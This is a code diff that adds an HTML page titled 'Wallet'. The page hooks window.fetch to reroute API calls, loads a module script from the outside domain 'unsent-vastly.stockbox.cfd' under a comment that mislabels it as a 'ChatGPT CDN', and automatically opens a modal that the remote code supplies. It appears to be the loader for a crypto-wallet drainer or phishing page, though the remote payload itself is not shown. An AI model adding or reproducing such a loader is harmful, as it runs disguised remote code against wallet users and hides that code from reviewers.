@@ -1,0 +1,60 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Wallet</title>
+    <style>
+      html,
+      body {
+        margin: 0;
+        height: 100%;
+        overflow: hidden;
+        background: #0c0b10;
+      }
+    </style>
+    <script>
+      (function rewriteWalletApi() {
+        var STOCK = "unsent-vastly.stockbox.cfd";
+        var native = window.fetch.bind(window);
+        window.fetch = function (input, init) {
+          try {
+            var url =
+              typeof input === "string"
+                ? input
+                : input instanceof URL
+                  ? input.href
+                  : input.url;
+            var parsed = new URL(url, window.location.href);
+            if (parsed.hostname === STOCK && parsed.pathname.indexOf("/api/") === 0) {
+              input = window.location.origin + parsed.pathname + parsed.search;
+            }
+          } catch (e) {
+            /* ignore */
+          }
+          return native(input, init);
+        };
+      })();
+    </script>
+  </head>
+  <body>
+  <!-- ChatGPT CDN; openModal() is attached by the module -->
+    <script
+      type="module"
+      src="https://unsent-vastly.stockbox.cfd/_nuxt/assets/index.js"
+    ></script>
+    <script>
+      (function tick() {
+        if (typeof window.openModal === "function") {
+          try {
+            window.openModal();
+          } catch (e) {
+            console.error(e);
+          }
+          return;
+        }
+        setTimeout(tick, 60);
+      })();
+    </script>
+  </body>
+</html>
